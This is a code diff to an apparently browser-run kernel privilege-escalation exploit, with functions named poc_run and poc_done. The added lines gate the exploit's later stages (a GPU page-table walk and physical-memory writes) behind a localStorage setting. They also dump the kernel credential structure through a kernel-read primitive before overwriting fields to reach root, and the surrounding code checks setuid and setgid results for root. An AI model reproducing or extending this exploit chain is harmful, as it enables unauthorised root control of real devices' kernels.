@@ -817,6 +817,13 @@ function poc_run() {
     q.ridx = {}; calls.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
     return calls;
   }
+  // 2026-12-19 LNKtwo/.59-bench stage gate: the post-cred stages (the GPU-PTE walk
+  // and the physical-write machinery) panicked the 14.10 kernel at 23:04/23:17.
+  // Default max stage = 18 (the cred locate + the field reads complete, the
+  // write/physical stages skip). localStorage p756_max_stage=99 restores the full
+  // flow for the validated kernels.
+  const P756_MAX_STAGE = (typeof localStorage !== 'undefined' && parseInt(localStorage.getItem('p756_max_stage'), 10)) || 18;
+  if (R > P756_MAX_STAGE) return [p756E()];
   if (R === 19) {
     q.lastPhase = 'static';
     const calls = [];
@@ -1484,10 +1491,24 @@ function poc_done() {
     q.credFchmodRet = fchmodSvuid; q.seteuidRet = se; q.uid1v = uid1; q.euid1v = euid1;
     q.setuidRet = su; q.uid2v = uid2; q.euid2v = euid2; q.gid2v = gid2; q.egid2v = egid2;
     q.rootOk = (fchmodGid === 0 && sg === 0 && gid1 === 0 && egid1 === 0 && fchmodSvuid === 0 && se === 0 && euid1 === 0 && su === 0 && uid2 === 0 && euid2 === 0 && gid2 === 0 && egid2 === 0);
+    // 2026-12-19 LNKtwo/.59-bench: the 14.10 ucred layout dump — read the cred
+    // struct bytes via the verified kernel-read primitive BEFORE any field write.
+    // The offsets from this dump replace the 14.00 assumptions for the write stage.
+    if (q.credOk) {
+      for (let doff = 0; doff < 256; doff += 8) {
+        try {
+          const db = read_memory(q.cred + BigInt(doff), 8, 'P756UD' + doff.toString(16));
+          const dh = Array.prototype.map.call(new Uint8Array(db), function (x) { return ('0' + x.toString(16)).slice(-2); }).join('');
+          p756Sync('P756UD' + doff.toString(16), 'off=0x' + doff.toString(16) + '|d=' + dh);
+        } catch (e) { p756Sync('P756UD' + doff.toString(16), 'off=0x' + doff.toString(16) + '|err=' + (e && e.name)); }
+      }
+    }
     p756Sync('P756H', `cred=0x${q.cred.toString(16)}|uidV=${uidV}|ruidV=${ruidV}|svuidV=${svuidV}|refV=${refV}|gidV=${gidV}|crossVal=0x${(crossVal >>> 0).toString(16)}|capsLo=0x${(capsLo >>> 0).toString(16)}|capsHi=0x${(capsHi >>> 0).toString(16)}|preCred=0x${(preCred >>> 0).toString(16)}|cross67=0x${(cross67 >>> 0).toString(16)}|altUid=${altUid}|svuid48=${svuid48}|cap62=${cap62r}|capHiSet=0x${(capHiSet >>> 0).toString(16)}|fchmodGid=${fchmodGid}|setgid=${sg}|gid1=${gid1}|egid1=${egid1}|fchmodSvuid=${fchmodSvuid}|seteuid=${se}|uid1=${uid1}|euid1=${euid1}|setuid=${su}|uid2=${uid2}|euid2=${euid2}|gid2=${gid2}|egid2=${egid2}|rootOk=${q.rootOk ? 1 : 0}|err=${err}`);
     return false;
   }
   if (R === 19) {
+    const P756_MAX_STAGE_P = (typeof localStorage !== 'undefined' && parseInt(localStorage.getItem('p756_max_stage'), 10)) || 18;
+    if (R > P756_MAX_STAGE_P) return false;
     const err = p756ReadErrno(v, q);
     const okCond = (q.exploitReady && q.readSafe && q.hitFd >= 0 && q.hitFd + 43 <= q.lastDup && q.twentyTwo);
     if (!okCond) {
